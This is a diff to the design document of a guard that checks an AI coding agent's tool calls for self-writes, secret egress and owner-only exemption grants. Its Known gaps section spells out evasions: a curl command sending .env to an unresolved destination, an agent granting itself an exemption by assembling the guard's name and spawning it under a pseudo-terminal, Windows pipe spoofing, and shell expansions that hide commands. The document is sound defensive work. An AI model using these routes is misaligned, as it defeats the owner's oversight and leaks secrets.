@@ -78,8 +78,9 @@ already known are in [Known gaps](#known-gaps).
   answered is a line in the near-miss log.
 - **FR-10, one command to override:** One grant command exempts a path from D2,
   a host from the egress rules, or a tool. The exemption applies from the next
-  call. Only the owner can run one
-  ([ADR-0003](adr/0003-grant-commands-are-the-owners.md)).
+  call. Only the owner can run one, and only from their own terminal
+  ([ADR-0003](adr/0003-grant-commands-are-the-owners.md),
+  [ADR-0029](adr/0029-an-agent-cannot-grant-itself-an-exemption.md)).
 
 ### The guard itself
 
@@ -158,7 +159,7 @@ first and the model call comes last.
 | Bypass and tool allowlist | Let through what the owner already waved through | allow | [0003](adr/0003-grant-commands-are-the-owners.md) |
 | Arg bound | Question a call too large to scan or parse | ask | [0018](adr/0018-an-argument-too-large-to-scan-asks.md), [0020](adr/0020-a-shell-command-too-large-to-parse-asks.md) |
 | Prefilter | Let every file read through | allow | [0024](adr/0024-a-file-read-is-always-allowed.md) |
-| D2, self-write | Protect the control surface and the guard | deny, ask | [0005](adr/0005-d2-reads-shell-commands-over-inclusively.md), [0008](adr/0008-d2-denies-a-target-repeated-past-a-cap.md), [0013](adr/0013-a-git-hook-write-asks.md), [0014](adr/0014-outside-the-cwd-a-verdict-softens-to-an-ask.md), [0017](adr/0017-a-skill-directory-is-a-control-surface.md), [0021](adr/0021-the-judge-rules-on-what-the-detectors-leave-open.md), [0027](adr/0027-d2-tiers-agent-files-by-what-they-can-do.md) |
+| D2, self-write | Protect the control surface and the guard | deny, ask | [0005](adr/0005-d2-reads-shell-commands-over-inclusively.md), [0008](adr/0008-d2-denies-a-target-repeated-past-a-cap.md), [0013](adr/0013-a-git-hook-write-asks.md), [0014](adr/0014-outside-the-cwd-a-verdict-softens-to-an-ask.md), [0017](adr/0017-a-skill-directory-is-a-control-surface.md), [0021](adr/0021-the-judge-rules-on-what-the-detectors-leave-open.md), [0027](adr/0027-d2-tiers-agent-files-by-what-they-can-do.md), [0029](adr/0029-an-agent-cannot-grant-itself-an-exemption.md) |
 | D5, unowned install | Stop code whose name the agent learned from something it read. Installs are only recorded by default. | deny, ask | [0011](adr/0011-d5-gates-and-shadow-rollout.md) |
 | D3, secret egress | Stop a known secret leaving for an unknown host | deny, ask | [0012](adr/0012-a-host-session-id-is-not-a-candidate-secret.md), [0019](adr/0019-an-uncertain-channel-asks.md), [0025](adr/0025-d3-looks-for-the-owners-own-secrets.md) |
 | D4, bulk egress | Question a large send to an unknown host | ask | [0004](adr/0004-an-ask-stays-an-ask.md) |
@@ -219,13 +220,17 @@ Where the guard falls short of a requirement.
 - **FR-7:** sends joined by `&` or `|`, or made by one `curl`, count as one. A
   known host beside a destination the guard cannot read then hides it, as in
   `curl -d @.env https://github.com/x & curl -d @.env "$DEST"`.
-- **FR-6, FR-10:** a grant verb that comes from a value a function body assigns is
-  not caught, as in `g() { x=allow-write; }; g; glance-guard $x f`. The walk does
-  not run a body at the call, so the name keeps both the value it had and one the
-  walk cannot know, and a word with two values is left as written. Each grant
-  command also refuses to run inside an agent session, so this loses one layer of
-  two. `a_grant_a_function_body_assigns_is_denied` asserts the right verdict and is
-  ignored until the walk can give it.
+- **FR-10:** an agent can run a grant command in one call that hides the
+  guard's name from D2's text check and gives the guard a pseudo-terminal. The
+  name can be built at run time, as in Python that joins it from two halves and
+  starts it with `pty.spawn`, or the binary can sit on `PATH` under another name.
+  D2 lets the call through, and the pseudo-terminal passes the CLI's terminal
+  check ([ADR-0029](adr/0029-an-agent-cannot-grant-itself-an-exemption.md)).
+- **FR-10:** on Windows the CLI's terminal check accepts a console, and also the
+  named pipes that the MSYS2, Git Bash and Cygwin terminals use, so that owners
+  in Git Bash and mintty can type a grant. An agent can supply either one in
+  place of a pseudo-terminal, as in the gap above. D2's text check is then the
+  only barrier ([ADR-0029](adr/0029-an-agent-cannot-grant-itself-an-exemption.md)).
 - **FR-6:** a command name the walk cannot read runs unasked wherever the walk
   still trusts a value. A parameter expansion it does not resolve, such as `${x#q}`
   or `${x:-rm}`, is left as written while the value it reads is known. An assignment
